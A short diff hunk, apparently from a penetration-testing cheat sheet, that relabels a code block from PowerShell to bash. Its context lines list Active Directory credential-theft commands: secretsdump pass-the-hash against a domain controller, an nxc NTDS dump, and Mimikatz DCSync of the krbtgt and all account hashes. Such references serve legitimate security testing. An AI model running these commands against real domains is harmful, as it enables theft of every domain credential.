@@ -109,7 +109,7 @@ impacket-secretsdump -just-dc domain.local/Administrator@DC_IP -hashes ':NTLM'
 nxc smb DC_IP -u Administrator -p pass --ntds
 ```
 
-```powershell
+```bash
 # Mimikatz DCSync
 lsadump::dcsync /user:krbtgt
 lsadump::dcsync /all /csv
